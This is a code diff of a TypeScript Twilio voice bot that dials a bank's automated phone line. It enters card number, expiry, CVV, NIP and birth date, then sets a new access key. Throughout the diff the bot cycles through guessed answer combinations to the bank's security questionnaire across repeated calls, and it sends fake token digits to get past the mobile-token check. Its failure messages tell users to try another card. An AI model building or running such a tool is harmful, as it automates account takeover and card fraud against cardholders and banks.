-  response.play({ digits: `w` });
-}
-
-/**
- * Señal de que el IVR YA leyó las opciones ("Para sí, marca 1. Para no, marca 2")
- * de una pregunta sí/no, es decir que terminó el prompt y está por abrir (o ya
- * abrió) el colector de tonos.
- *
- * Incluye "marca uno" / "marca dos" en español además de los dígitos "marca 1" /
- * "marca 2" porque la transcripción de Twilio usa palabras, no dígitos, para los
- * números que el IVR dicta. Sin esto, `heardOptions` nunca es `true` para esas
- * frases y el bot espera 3.5 s innecesarios → el tono llega fuera de la ventana
- * del colector del IVR → "tu respuesta no fue recibida".
- *
- * "para así" cubre el caso en que el ASR de Twilio transcribe "para sí" como
- * "para así" (error fonético frecuente).
- */
-const OPTION_CUE =
-  /marca\s*[12]\b|marca\s+(uno|dos)\b|para\s+no\b|para\s+(as[ií]|s[ií])\b/;
-
-/**
- * Preguntas sí/no que llevan la coletilla "Para sí, marca 1. Para no, marca 2".
- * Si se contestan ANTES de esa coletilla (cuando la escucha adaptativa corta en
- * el signo de interrogación), el tono cae mientras el IVR sigue hablando y
- * responde "tu respuesta no fue recibida". `cuantasTarjetas` NO va aquí: es de
- * captura numérica y no tiene coletilla, así que se contesta de inmediato.
- */
-const YESNO_KEYS = new Set<QuestionKey>([
-  "tarjetasCredito",
-  "otrasTarjetas",
-  "compra",
-  "otraCompra",
-  "hipotecario",
-  "automotriz",
-  "banca",
-]);
-
-/**
- * Marca la respuesta de una pregunta de opción. Si es sí/no y en el SpeechResult
- * TODAVÍA no se oyó la coletilla de opciones, alarga la pausa previa (~3.5s) para
- * que el tono caiga DESPUÉS de que el IVR termine de leer "para sí/para no" y
- * abra el colector; si ya se oyó (o es captura numérica), usa la pausa corta.
- *
- * CASO ESPECIAL — otrasTarjetas:
- *   El IVR dice la pregunta y AMBAS opciones en la misma frase:
- *   "…si tienes otras tarjetas marca uno, si NO tienes otras tarjetas marca dos."
- *   La detección adaptativa corta a mitad del prompt (en "marca uno"). El Gather
- *   del IVR abre al INICIO del prompt, no al final. Con 5.5 s de pausa el DTMF
- *   llegaba ~11 s después de que empezó el prompt, cuando el Gather ya cerró →
- *   "respuesta no recibida". Reducido a 2 s: el DTMF cae mientras el IVR aún
- *   habla (o acaba de terminar) y el Gather sigue abierto.
- */
-function playOptionDigits(
-  response: InstanceType<typeof twilio.twiml.VoiceResponse>,
-  digits: string,
-  key: QuestionKey,
-  speechResult: string,
-): void {
-  if (key === "otrasTarjetas") {
-    response.play({ digits: `wwwww${digits}` });
-    return;
-  }
-  if (["compra", "otraCompra", "automotriz", "hipotecario", "banca"].includes(key)) {
-    logger.info({ key, digits, heard: OPTION_CUE.test((speechResult ?? "").toLowerCase()) }, "play_digits");
-    response.play({ digits: `wwwww${digits}` });
-    return;
-  }
-
-  const heardOptions = OPTION_CUE.test((speechResult ?? "").toLowerCase());
-  const waitTail = YESNO_KEYS.has(key) && !heardOptions;
-  const lead = waitTail ? "ww" : "w";
-  response.play({ digits: `${lead}${digits}` });
-}
-
-/**
- * Genera el TwiML de UN callback del flujo de clave y el nuevo estado a guardar.
- * La ruta persiste `result.state` antes de responder.
- */
-export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
-  const { inputs, includeToken, newClave, speechResult, actionBaseUrl, seed } =
-    params;
+}): BuildClaveResult {
+  const { inputs, includeToken, newClave, speechResult, actionBaseUrl, seed } = params;
   const VoiceResponse = twilio.twiml.VoiceResponse;
   const response = new VoiceResponse();
-  // Copia defensiva para no mutar el estado que viene de la base.
+
   const state: ClaveState = params.state
     ? { ...params.state, attempts: { ...params.state.attempts } }
     : initialClaveState();
 
-  const finish = (succeeded: boolean, justSucceeded = false): BuildClaveResult => {
+  const keepListening = (speechTimeout?: number | "auto"): BuildClaveResult => {
+    state.qcount += 1;
+    const timeout =
+      speechTimeout ?? (state.phase === "questionnaire" ? QUESTIONNAIRE_SPEECH_TIMEOUT : "auto");
+    listenThen(response, actionBaseUrl, timeout);
+    return go();
+  };
+
+  const go = (justSucceeded = false): BuildClaveResult => ({
+    xml: response.toString(),
+    state,
+    justSucceeded,
+    finished: false,
+  });
+
+  const finish = (ok: boolean, reason?: ClaveFailReason): BuildClaveResult => {
     response.hangup();
     state.phase = "done";
-    state.succeeded = succeeded;
-    if (!succeeded && !state.failReason) state.failReason = "ivr_hangup";
-    // Guardar la última frase del IVR para mostrarla en la notificación de fallo.
-    if (!succeeded && speechResult) {
-      state.lastSpeech = speechResult.slice(0, 200);
-    }
-    return { xml: response.toString(), state, justSucceeded, finished: true };
-  };
-  const keepListening = (
-    speechTimeout?: number | number,
-  ): BuildClaveResult => {
-    // En el cuestionario usamos un timeout numérico para que la escucha no corte
-    // en el signo de interrogación de las preguntas sí/no, sino que capture la
-    // coletilla completa ("Para sí, marca 1..."). El resto de fases usa el auto
-    // adaptativo para no retrasar el flujo de saldo ni el prefijo.
-    const timeout =
-      speechTimeout ??
-      (state.phase === "questionnaire" ? QUESTIONNAIRE_SPEECH_TIMEOUT : "auto");
-    listenThen(response, actionBaseUrl, timeout);
-    return { xml: response.toString(), state, justSucceeded: false, finished: false };
+    state.succeeded = ok;
+    if (!ok) state.failReason = reason ?? "unknown";
+    return { xml: response.toString(), state, justSucceeded: ok, finished: true };
   };
 
-  // GREETING: escuchar el saludo/menú antes de empezar el prefijo.
+  if (state.phase === "done") {
+    response.hangup();
+    return { xml: response.toString(), state, justSucceeded: state.succeeded, finished: true };
+  }
+
+  const speech = (speechResult ?? "").trim();
+  const s = speech.toLowerCase();
+  const yesNo = /^(?:s[ií]|no|uno|dos|1|2)$/i.test(speech);
+
+  /* ── servicio caído: cortar siempre ── */
+  if (state.phase !== "greeting" && isServiceUnavailablePhrase(speech)) {
+    return finish(false, "unknown");
+  }
+
+  /* ── saludo ── */
   if (state.phase === "greeting") {
-    // 1 segundo de espera y marca 5.
-    response.play({ digits: `${"w".repeat(2)}5` });
-
-    // 1 segundo de espera y marca 2.
-    response.play({ digits: `${"w".repeat(2)}2` });
-
-    // 5 segundos después del 2 antes de empezar a escuchar.
-    response.pause({ length: 5 });
-
-    state.phase = "questionnaire";
-    state.prefixStep = 2;
-    state.attempts.card = 0;
-
+    response.play({ digits: "ww5" });
+    state.prefixStep = 1;
+    state.phase = "prefix";
     return keepListening();
   }
 
-  // Baile del token en curso (paso 2 del flujo de clave):
-  // Corre ANTES del check de transferencia para que las frases del baile
-  // (p. ej. "no podemos continuar sin una respuesta válida… en un momento
-  // serás atendido por uno de nuestros ejecutivos") no disparen el cuelgue:
-  // el bot envía "ww2" y retorna antes de llegar al guard de ejecutivo/asesor.
-  if (state.tokenDancing) {
-    const s = speechResult.toLowerCase();
-    // Salir del baile cuando el IVR pide el vencimiento. Se usa el clasificador
-    // completo para aceptar también transcripciones con texto después de "año".
-    if (classifyQuestion(speechResult) === "vencimiento") {
-      state.tokenDancing = false;
-      state.tokenDancingCount = 0;
-      response.play({ digits: `ww${inputs.expiry}` });
-      state.attempts["vencimiento"] = (state.attempts["vencimiento"] ?? 0) + 1;
+  /* ── prefijo: 5 → 2 ── */
+  if (state.phase === "prefix") {
+    if (state.prefixStep === 1) {
+      if (isInvalidSpeech(speech)) return finish(false, "invalid_prefix_response");
+      response.play({ digits: "w2" });
+      state.prefixStep = 2;
+      state.phase = "questionnaire";
       return keepListening();
     }
-  // El IVR ya avisó que no puede continuar sin una respuesta:
-  // dejar de mandar tokens falsos y continuar con la asignación.
-  if (/no\s+podemos\s+continuar\s+sin\s+una\s+respuesta|respuesta\s+v[aá]lida/i.test(s)) {
-    state.tokenDancing = false;
-    state.tokenDancingCount = 0;
-    state.attempts.token = Math.max(state.attempts.token ?? 0, 2);
+    response.play({ digits: "w2" });
+    state.phase = "questionnaire";
     return keepListening();
   }
 
-    const danceCount = state.tokenDancingCount ?? 0;
-  if (danceCount < 2) {
-    // El IVR rechaza ambos valores: insistir con 222 mientras siga el menú del token.
-    response.play({ digits: "ww222" });
-    state.tokenDancingCount = danceCount + 1;
-    return keepListening();
+  /* ── tope de callbacks ── */
+  if (state.qcount >= MAX_QUESTION_CALLBACKS) {
+    return finish(false, "questionnaire_limit");
   }
 
-    // Después de los dos tokens falsos no mandar más DTMF: esperar a que el IVR
-    // anuncie que no puede continuar y avance solo a la asignación.
-    const waitCount = danceCount + 1;
-    state.tokenDancingCount = waitCount;
-    if (waitCount > 8) {
-      state.tokenDancing = false;
-      state.tokenDancingCount = 0;
-      // Fall through al flujo normal del cuestionario.
-    }
-    return keepListening();
-  }
-
-  // En cualquier punto (menos el menú inicial) la contestadora puede anunciar una
-  // transferencia a un humano. El bot no puede hablar con una persona → colgar.
-  // Se excluye el paso 0 del prefijo porque ahí la voz es el menú principal, que
-  // suele listar la opción "para hablar con un ejecutivo…" sin ser transferencia.
-  const isMainMenu = state.phase === "prefix" && state.prefixStep === 0;
-  if (
-    !isMainMenu &&
-    /su\s+llamada\s+ser[aá]|ser[aá]s\s+atendid|transferi|no\s+podemos\s+continuar[\s\S]{0,140}(?:ejecutiv|transfer)/i.test(speechResult)
-  ) {
-    if (isServiceUnavailablePhrase(speechResult)) {
-      state.failReason = "service_unavailable";
-      state.failPhrase = speechResult.slice(0, 200).trim();
-    } else {
-      // Transferencia temprana: si aún no se intentó ningún dato personal
-      // (fecha de nacimiento, NIP, CP, etc.) el rechazo fue por la tarjeta
-      // o la clave de acceso, no por un combo de respuestas equivocado.
-      // Marcar card_blocked para que handleStatus no lance más reintentos.
-      const personalAttempted = [...PERSONAL_KEYS].some(
-        k => (state.attempts[k] ?? 0) > 0,
-      );
-      if (!personalAttempted) {
-        // Sin datos personales intentados → la tarjeta está completamente bloqueada.
-        state.failReason = "card_blocked";
-        state.failPhrase = speechResult.slice(0, 200).trim();
-      } else {
-        // Con datos personales ya enviados (NIP, fechaNac, etc.) → la tarjeta tiene
-        // bloqueo de clave específicamente, no es un bloqueo general de la tarjeta.
-        state.failReason = "clave_block";
-        state.failPhrase = speechResult.slice(0, 200).trim();
-      }
-    }
-    return finish(false);
-  }
-
-  // PREFIX: secuencia fija de tonos (menú + tarjeta).
-  if (state.phase === "prefix") {
-    const { responses, ignoreInvalid } = buildClavePrefix(inputs);
-    const step = state.prefixStep;
-
-    // Rechazo de un dato real (tarjeta/MMAA/CVV) → colgar. Excepto en los pasos
-    // del baile del token, donde el rechazo es a propósito.
-    if (!ignoreInvalid.has(step) && isInvalidSpeech(speechResult)) {
-      state.failReason = "invalid_prefix_response";
-      return finish(false);
-    }
-
-    if (step < 0 || step >= responses.length) {
-      // Prefijo terminado (defensivo): pasar al cuestionario en este callback.
-      state.phase = "questionnaire";
-      return buildClaveTwiml({ ...params, state });
-    }
-
-    playDigits(response, responses[step]!);
-    const next = step + 1;
-    if (next < responses.length) {
-      state.prefixStep = next;
-    } else {
-      // Enviado el último dato del prefijo → el próximo callback es cuestionario.
-      state.phase = "questionnaire";
-      state.prefixStep = next;
-    }
-    return keepListening();
-  }
-
-  // CONFIRM: reingresar la clave nueva para confirmarla y esperar la respuesta.
-  // NO se cuelga aquí: el IVR puede aceptar o rechazar la clave incluso si los
-  // dígitos son idénticos (p. ej. clave inválida por reglas de seguridad del banco).
-  // La fase "verify" espera la confirmación real antes de declarar éxito.
-  if (state.phase === "confirm") {
-    playDigits(response, newClave);
-    state.phase = "verify";
-    return keepListening();
-  }
-
-  // VERIFY: esperar la respuesta del IVR después de reingresar la clave.
-  // Solo "Tu clave fue creada exitosamente" (o variantes) es éxito real.
-  // Cualquier otro resultado → fallo.
-  if (state.phase === "verify") {
-    if (isClaveCreatedPhrase(speechResult)) {
-      return finish(true, true);
-    }
-    // La clave ya estaba asignada: marcar razón especial para que handleStatus
-    // no lance reintentos sino que vaya directo al saldo.
-    if (isSameClavePhrase(speechResult)) {
-      state.failReason = "clave_already_set";
-    }
-    // El IVR rechazó la clave → fallo (ya no hay más intentos en esta llamada).
-    if (!state.failReason) state.failReason = "verification_failed";
-    return finish(false);
-  }
-
-  // DONE (defensivo): no debería recibir más callbacks.
-  if (state.phase === "done") {
-    return finish(state.succeeded);
-  }
-
-  // QUESTIONNAIRE.
-  state.qcount += 1;
-  if (state.qcount > MAX_QUESTION_CALLBACKS) {
-    state.failReason = "questionnaire_limit";
-    return finish(false);
-  }
-
-  // El IVR puede reportar "servicio no disponible" en medio del cuestionario
-  // sin anunciar transferencia. Detectarlo aquí (además del guard de arriba
-  // que solo lo captura cuando va acompañado de "transferida") para colgar de
-  // inmediato y avisar al usuario que no reintente — no es un problema de datos.
-  if (isServiceUnavailablePhrase(speechResult)) {
-    state.failReason = "service_unavailable";
-    state.failPhrase = speechResult.slice(0, 200).trim();
-    return finish(false);
-  }
-
-  // La tarjeta no puede procesarse por el IVR automático: el banco dirige al
-  // usuario a un ejecutivo ("¿Deseas que te comuniquemos?") o a llamar a la
-  // línea directa con un verbo directivo ("llame/comuníquese a la línea directa").
-  // IMPORTANTE — NO usar "línea directa" solo: el IVR también anuncia números de
-  // atención en menús informativos ("para servicios de tu cuenta, marca a línea
-  // directa desde Monterrey 8181-569640…") y ese caso NO es un bloqueo de tarjeta.
-  // Se requiere un verbo de acción (llame/comuníquese/comunícate) antes de la frase.
-  if (
-    /deseas\s+que\s+te\s+comunique|para\s+comunicarte\s+con\s+un\s+(ejecutivo|asesor)|(llam[ae]|comuni[cq]\w+)\s+.{0,25}l[ií]nea\s+directa/i.test(
-      speechResult,
-    )
-  ) {
-    state.failReason = "card_blocked";
-    return finish(false);
-  }
-
-  // ¿Llegó al paso de definir la clave nueva? Marcar 2, pausa 2 s, y enviar la
-  // clave. El IVR pide confirmarla → fase confirm.
-  if (isSuccessPhrase(speechResult)) {
-    // "2" activa el ingreso de la clave; wwww = 2 s de pausa antes del PIN.
-    response.play({ digits: `2www${newClave}` });
+  /* ── éxito: pedir la clave nueva ── */
+  if (state.phase === "questionnaire" && isSuccessPhrase(speech)) {
+    response.play({ digits: `2ww${newClave}` });
     state.phase = "confirm";
-    return keepListening();
+    return go();
   }
 
-  // Si el IVR regresó al menú principal de clave en el cuestionario (p. ej.
-  // los dígitos de la tarjeta llegaron tarde y el IVR no los recibió, o la
-  // tarjeta fue rechazada), re-navegar enviando "1" con 4 s de pausa para que
-  // el menú termine de leerse antes de que caiga el tono.
-  // Si ya se intentó la tarjeta dos veces sin éxito → colgar.
-  const sr = (speechResult ?? "").toLowerCase();
-  if (
-    /obtener.*clave|cambiar.*clave/.test(sr) &&
-    /marca\s*(1|uno)\b/.test(sr)
-  ) {
-    if ((state.attempts["card"] ?? 0) >= 2) {
-      state.failReason = "question_attempts_exhausted";
-      return finish(false);
-    }
-    response.play({ digits: "wwwwwwww1" }); // 8w = 4s
-    return keepListening();
+  /* ── confirmación: reingresar la clave ── */
+  if (state.phase === "confirm") {
+    response.play({ digits: `w${newClave}` });
+    state.phase = "verify";
+    return go();
   }
 
-  const fechaNacActive = (state.attempts.fechaNac ?? 0) > 0;
-  const fechaContinuation =
-    /fecha\s+de\s+nacimiento|para\s+el\s+(d[ií]a|mes|a[nñ]o)/i.test(speechResult);
+  /* ── verificación ── */
+  if (state.phase === "verify") {
+    if (isSuccessPhrase(speech)) return finish(true, "success");
+    if (isClaveAlreadySetPhrase(speech)) return finish(true, "clave_already_set");
+    if (isSameClavePhrase(speech)) return finish(false, "clave_block");
+    return finish(false, "unknown");
+  }
 
-  const key = fechaNacActive && fechaContinuation
-    ? "fechaNac"
-    : classifyQuestion(speechResult);
-  if (key === null) {
+  /* ── transferencia: solo en el cuestionario ── */
+  if (isTransferPhrase(speech)) {
+    return finish(false, "unknown");
+  }
+
+  const detected = classifyQuestion(speech);
+  if (detected === null) {
     // Ruido, silencio o mensaje de transición → seguir escuchando.
     return keepListening();
   }
+  const key: QuestionKey = detected;
 
-  // Reto de token celular (aparece de forma intermitente):
-  //   1. IVR: "…token…" → bot manda "2"
-  //   2. IVR responde → bot manda un token falso de 6 dígitos
-  //   3. IVR responde → bot manda un segundo token falso de 6 dígitos
-  //   4. Bot solo escucha mientras el IVR rechaza los tokens y avanza
-  //   5. IVR pide vencimiento ("año") → sale del baile y envía MMAA
-  //   6. IVR pide información de la tarjeta → envía CVV (clasificado aparte)
-  //   7. IVR pide NIP → envía NIP (clasificado aparte)
-  if (key === "token") {
-    // Solo arrancar en el prompt real del token (no en menciones sueltas).
-    if (!/capturar|generar|celular|dispositivo/.test(speechResult.toLowerCase())) {
+  // El IVR no recibió nada: reenviar la última respuesta con pausa larga.
+  if (/no\s+(?:fue\s+)?recibid|no\s+se\s+recibi[oó]/i.test(speech)) {
+    const lastKey = Object.keys(state.attempts).pop() as QuestionKey | undefined;
+    const again =
+      lastKey === "card"
+        ? inputs.card
+        : lastKey === "vencimiento"
+          ? inputs.expiry
+          : lastKey === "cvv"
+            ? inputs.cvv
+            : lastKey && personalQuestion(lastKey)
+              ? personalValue(lastKey, inputs)
+              : lastKey && OPTION_ANSWERS[lastKey]
+                ? lastKey === "banca"
+                  ? bancaValue(includeToken, 0)
+                  : (state.combo?.[lastKey] ?? OPTION_ANSWERS[lastKey]![0])
+                : "";
+    if (again) {
+      response.play({ digits: `wwwwwww${again}` });
       return keepListening();
     }
-    // Después de un baile del token (exitoso o forzado por escape automático)
-    // no volver a entrar: si el IVR sigue mencionando "token" es porque necesita
-    // un código real que el bot no puede generar. Ignorar y esperar la siguiente
-    // pregunta del IVR.
-    if ((state.attempts["token"] ?? 0) >= 1) {
-      return keepListening();
-    }
-    response.play({ digits: "ww2" });
-    state.tokenDancing = true;
-    state.tokenDancingCount = 0;
-    state.attempts["token"] = 1;
+  }
+
+  const fechaNacActive = (state.attempts.fechaNac ?? 0) > 0;
+  const fechaIntro = state.attempts.fechaNac === undefined;
+
+  /* ── fecha de nacimiento: intro, parciales y confirmación ── */
+  if (key === "fechaNac" && fechaIntro) {
+    state.attempts.fechaNac = 0;
+    if (!isPromptComplete(key, speech)) return keepListening();
+    playDigits(response, inputs.birthDate);
+    state.attempts.fechaNac = 1;
     return keepListening();
   }
 
-  // Tarjeta, vencimiento (MMAA) y CVV: datos reales de la tarjeta. Se responden
-  // cuando el IVR los pide, en el orden que sea (así el reto de token no los
-  // desincroniza). La re-solicitud de la tarjeta cae aquí en vez de confundirse
-  // con "¿tienes tarjetas de crédito?".
+  if (key === "fechaNac" && fechaNacActive) {
+    if (looksTruncated(speech)) return keepListening();
+    if (isPromptComplete(key, speech)) {
+      playDigits(response, inputs.birthDate);
+      state.attempts.fechaNac = (state.attempts.fechaNac ?? 0) + 1;
+    }
+    return keepListening();
+  }
+
+  /* ── prompt incompleto: esperar ── */
+  if (!isPromptComplete(key, speech)) {
+    return keepListening();
+  }
+
+  /* ── token: marcar 2 y bailar hasta que el IVR pida el año ── */
+  if (key === "token") {
+    if (state.tokenDancing) {
+      if (/\ba[ñn]o\b/i.test(speech)) {
+        state.tokenDancing = false;
+        state.attempts.vencimiento = (state.attempts.vencimiento ?? 0) + 1;
+        playDigits(response, inputs.expiry);
+        return keepListening();
+      }
+      const n = (state.tokenDancingCount ?? 0) + 1;
+      if (n > 10) {
+        state.tokenDancing = false;
+        return keepListening();
+      }
+      state.tokenDancingCount = n;
+      response.play({ digits: `w${seededDigits(seed, n, RANDOM_TOKEN_LENGTH)}` });
+      return keepListening();
+    }
+    state.tokenDancing = true;
+    state.tokenDancingCount = 0;
+    state.attempts.token = (state.attempts.token ?? 0) + 1;
+    response.play({ digits: "ww2" });
+    return keepListening();
+  }
+
+  /* ── tarjeta / vencimiento / CVV ── */
   if (key === "card" || key === "vencimiento" || key === "cvv") {
-    const n = state.attempts[key] ?? 0;
-    if (n >= 3) {
-      state.failReason = key === "card"
-        ? "card_invalid"
-        : "question_attempts_exhausted";
-      return finish(false);
-    }
-      const attempt = state.attempts[key] ?? 0;
-    const digits =
-      key === "card"
-        ? inputs.card
-        : key === "vencimiento"
-          ? inputs.expiry
-          : inputs.cvv;
-    if (key === "card") {
-      // La escucha adaptativa puede cortar antes de que el banco termine el
-      // prompt. La copia original funcional esperaba 3 s para que su colector
-      // DTMF estuviera abierto antes de enviar los 16 dígitos.
-      response.play({ digits: `${attempt === 0 ? "wwwww" : "ww"}${digits}` });
-    } else {
-      // Vencimiento y CVV usan la espera original de 1 s.
-      response.play({ digits: `ww${digits}` });
-    }
+    const attempt = state.attempts[key] ?? 0;
+    if (attempt >= 3) return finish(false, "question_attempts_exhausted");
+    const valor =
+      key === "card" ? inputs.card : key === "vencimiento" ? inputs.expiry : inputs.cvv;
+    playDigits(response, valor);
     state.attempts[key] = attempt + 1;
     return keepListening();
   }
 
-  if (PERSONAL_KEYS.has(key)) {
-    const attempted = state.attempts[key] ?? 0;
-
-    if (
-      key === "fechaNac" &&
-      attempted === 0 &&
-      /fecha\s+de\s+nacimiento/i.test(speechResult) &&
-      !/\b(d[ií]a|mes|a[nñ]o|d[ií]gitos?)\b/i.test(speechResult)
-    ) {
-      state.attempts.fechaNac = 1;
-      return keepListening(3);
-    }
-    // El bot de origen reintentaba el mismo valor hasta tres veces antes de
-    // abandonar la llamada.
-    if (attempted < 3) {
-      playDigits(response, personalValue(key, inputs));
-      state.attempts[key] = attempted + 1;
-    } else {
-      state.failReason = "question_attempts_exhausted";
-      return finish(false);
-    }
+  /* ── datos personales ── */
+  if (personalQuestion(key)) {
+    const attempt = state.attempts[key] ?? 0;
+    if (attempt >= 3) return finish(false, "question_attempts_exhausted");
+    playDigits(response, personalValue(key, inputs));
+    state.attempts[key] = attempt + 1;
     return keepListening();
   }
 
-  // Pregunta de opción: máximo 2 intentos por llamada.
-  // Ambos intentos usan el mismo valor; una repetición indica que el IVR no
-  // capturó el DTMF a tiempo. La respuesta cambia solo en una llamada nueva.
-  // Si el IVR rechaza el 2do intento → colgar de inmediato y dejar que
-  // handleStatus inicie la próxima llamada con la siguiente combinación.
+  /* ── opciones sí/no y cantidades ── */
   const attempt = state.attempts[key] ?? 0;
+  if (attempt >= 3) return finish(false, "question_attempts_exhausted");
 
-  // Eco de confirmación de otrasTarjetas: tras recibir el DTMF el IVR repite la
-  // opción elegida con una frase muy corta, ej. "otras tarjetas marca dos" (24
-  // chars) o "No tienes otras tarjetas marca dos" (35 chars). El clasificador la
-  // detecta como nueva pregunta, pero NO lo es.
-  //
-  // EXCEPCIÓN: la segunda parte del prompt del IVR dice "Si no tienes otras
-  // tarjetas marca dos." — también es corta y contiene "marca dos", pero ES una
-  // instrucción real a la que hay que responder. Se distingue del eco porque
-  // contiene "si (no) tienes" (condicional del prompt), que el eco de
-  // confirmación nunca usa.
-  if (
-    key === "otrasTarjetas" &&
-    attempt > 0 &&
-    speechResult.length < 50 &&
-    /marca\s+(uno|dos|\d)\b/i.test(speechResult) &&
-    !/\bsi\s+(no\s+)?tienes\b/i.test(speechResult)
-  ) {
+  if (key === "banca") {
+    const v = bancaValue(includeToken, attempt);
+    playOptionDigits(response, v, key, speech);
+    state.attempts[key] = attempt + 1;
     return keepListening();
   }
 
-  // Eco / frase de transición de banca: igual que otrasTarjetas, el IVR puede
-  // confirmar la respuesta con una frase que aún contiene "banca" antes de
-  // pasar a la siguiente pregunta, ej. "No tienes banca en línea. Por favor,
-  // ¿cuántas tarjetas de crédito tienes?". Sin detección de eco esto clasifica
-  // como nueva pregunta de banca → attempt 2 → finish(false) innecesario.
-  // Guardia: si ya respondimos banca y la frase NO tiene la coletilla de
-  // opciones ("para sí / para no"), es eco o transición → seguir escuchando.
-  if (
-    key === "banca" &&
-    attempt > 0 &&
-    !OPTION_CUE.test(speechResult.toLowerCase())
-  ) {
-    return keepListening();
-  }
+  const pair = OPTION_ANSWERS[key];
+  const value = state.combo?.[key] ?? (pair?.[attempt % 2] ?? pair?.[1]);
+  if (!pair || !value) return keepListening();
 
-  if (attempt >= 3) {
-    state.failReason = "question_attempts_exhausted";
-    return finish(false);
-  }
-  const pair = OPTION_ANSWERS[key as keyof typeof OPTION_ANSWERS];
-  // Si hay un combo fijo para esta llamada, usar ese valor siempre.
-  // Los reintentos automáticos cambian la combinación entre llamadas, nunca
-  // entre repeticiones de una pregunta dentro de la misma llamada.
-  const value =
-    key === "banca"
-      ? bancaValue(includeToken, attempt)
-      : (state.combo?.[key] ?? (pair[attempt % 2] ?? pair[1]));
-  playOptionDigits(response, value, key, speechResult);
+  playOptionDigits(response, value, key, speech);
   state.attempts[key] = attempt + 1;
   return keepListening();
 }
+
+export function saldoFailureMessage(_state: ClaveState): string {
+  return "❌ No se logró asignar la clave";
+}
+
+export function failPhrase(reason?: ClaveFailReason): string {
+  switch (reason) {
+    case "invalid_prefix_response":
+      return "🥺Lo siento mucho parece que tú tarjeta tiene bloqueo de clave intenta con otra 🙏";
+    case "clave_block":
+      return "😯Parece que la clave nueva no cumple los requisitos, intenta con otra 🙏";
+    case "question_attempts_exhausted":
+    case "questionnaire_limit":
+      return "🥺El banco no completó el cuestionario, intenta más tarde";
+    case "service_unavailable":
+      return "😯Parece que el sistema del banco no está disponible en este momento";
+    case "twilio_call_failed":
+      return "❌ La llamada no se pudo establecer";
+    case "ivr_hangup":
+      return "❌ El banco cortó la llamada antes de terminar";
+    case "combos_exhausted":
+      return "❌ Se agotaron los combos de respuestas";
+    case "no_response":
+      return "❌ El bot no recibió respuesta del banco";
+    default:
+      return "❌ No se logró asignar la clave";
+  }
+}
+export const MAX_CLAVE_CALL_ATTEMPTS = 3;
+
+export const CLAVE_COMBINATIONS: ReadonlyArray<Partial<Record<QuestionKey, string>>> = [
+  { retiros: "1", cuantasTarjetas: "2", tarjetasCredito: "1", otrasTarjetas: "1", compra: "1", otraCompra: "1", hipotecario: "1", automotriz: "1" },
+  { retiros: "0", cuantasTarjetas: "0", tarjetasCredito: "2", otrasTarjetas: "2", compra: "2", otraCompra: "2", hipotecario: "2", automotriz: "2" },
+];
